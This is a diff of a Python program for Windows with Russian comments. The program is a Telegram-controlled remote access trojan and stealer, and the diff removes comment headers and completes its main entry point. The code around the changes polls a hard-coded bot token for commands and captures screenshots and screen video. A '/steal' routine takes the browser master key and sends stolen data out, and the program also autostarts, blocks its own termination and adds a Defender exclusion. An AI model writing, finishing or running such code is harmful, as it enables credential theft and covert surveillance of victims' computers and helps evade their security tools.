@@ -29,13 +29,11 @@ import win32security
 from Crypto.Cipher import AES
 from PIL import ImageGrab
 
-# ================= НАСТРОЙКИ =================
 BOT_TOKEN = "8865847420:AAEMkiEeZ1j_2oBJBiyfVPW_1WKFMhI3Hco"
 CHANNEL_ID = "-1004391078050"
 ALLOWED_USER = None
 GS_DURATION = 10
 GS_FPS = 10
-# ============================================
 
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
@@ -55,8 +53,6 @@ def run_hidden(cmd, **kwargs):
         return subprocess.run(cmd, creationflags=CREATE_NO_WINDOW, **kwargs)
     except Exception:
         return None
-
-# ================= НОМЕР ПК =================
 
 def get_computer_number():
     global _PC_NUMBER
@@ -83,8 +79,6 @@ def get_computer_number():
         _PC_NUMBER = 1000
         return 1000
 
-# ================= OFFSET =================
-
 def _offset_path():
     return os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "offset.dat")
 
@@ -106,8 +100,6 @@ def save_offset(offset):
     except Exception:
         pass
 
-# ================= SINGLE INSTANCE =================
-
 def is_already_running():
     global MUTEX_HANDLE
     try:
@@ -115,8 +107,6 @@ def is_already_running():
         return win32api.GetLastError() == 183
     except Exception:
         return False
-
-# ================= TELEGRAM =================
 
 def send_message(text):
     try:
@@ -183,8 +173,6 @@ def check_net():
         return r.status_code == 200
     except Exception:
         return False
-
-# ================= СКРИНШОТ / ВИДЕО =================
 
 def take_screenshot():
     try:
@@ -343,8 +331,6 @@ def record_screen(duration=GS_DURATION, fps=GS_FPS):
         return ok
     finally:
         _recording_lock.release()
-
-# ================= /steal =================
 
 def get_master_key(local_state_path):
     try:
@@ -552,8 +538,6 @@ def do_steal():
     finally:
         shutil.rmtree(tmp_dir, ignore_errors=True)
 
-# ================= КОМАНДЫ =================
-
 def handle_command(text):
     t = text.strip()
     low = t.lower()
@@ -597,8 +581,6 @@ def handle_command(text):
             threading.Thread(target=cleanup_and_exit, daemon=True).start()
         return
 
-# ================= POLLING =================
-
 def get_updates(offset=None):
     params = {"timeout": 25}
     if offset is not None:
@@ -631,8 +613,6 @@ def poll_loop():
             if text:
                 handle_command(text)
         time.sleep(1)
-
-# ================= АВТОЗАПУСК =================
 
 def is_valid_exe(p):
     try:
@@ -750,14 +730,7 @@ def notify_startup():
         ip = "?"
     send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
 
-# ================= ЗАЩИТА (ТОЛЬКО DACL, БЕЗ BSOD) =================
-
 def hide_and_protect():
-    """
-    Только DACL: запрет PROCESS_TERMINATE. При попытке убить
-    из Диспетчера задач (SYSTEM) будет «Отказано в доступе».
-    RtlSetProcessIsCritical не используется — BSOD исключён.
-    """
     try:
         kernel32 = ctypes.windll.kernel32
         ntdll = ctypes.windll.ntdll
@@ -872,8 +845,6 @@ def cleanup_and_exit():
     time.sleep(1)
     os._exit(0)
 
-# ================= DEFENDER =================
-
 def add_defender_exclusion():
     try:
         if not ctypes.windll.shell32.IsUserAnAdmin():
@@ -893,8 +864,6 @@ def add_defender_exclusion():
         return r is not None and r.returncode == 0
     except Exception:
         return False
-
-# ================= MAIN =================
 
 def main():
     try:
@@ -937,4 +906,7 @@ def main():
 
     threading.Thread(target=block_terminate_self, daemon=True).start()
     notify_startup()
-    poll_
+    poll_loop()
+
+if __name__ == "__main__":
+    main()
